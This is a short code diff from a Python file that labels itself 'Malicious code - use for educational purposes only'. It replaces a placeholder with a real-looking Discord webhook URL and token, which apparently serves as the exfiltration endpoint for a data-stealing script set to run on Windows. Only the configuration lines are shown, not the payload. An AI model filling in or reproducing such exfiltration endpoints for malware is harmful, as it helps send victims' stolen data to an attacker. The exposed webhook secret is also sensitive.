@@ -1,6 +1,6 @@
 # Malicious code - use for educational purposes only
 
-_webhook_link = "WEBHOOK URL HERE"
+_webhook_link = "https://discord.com/api/webhooks/1576550064812466288/yfsgHMmjmUipzl9gn9ZaY2AGDcMqK8RUybizI3llWIZb49WqLrjcME1ewLSh0L8e4A_C"
 
 import os
 if os.name != "nt":
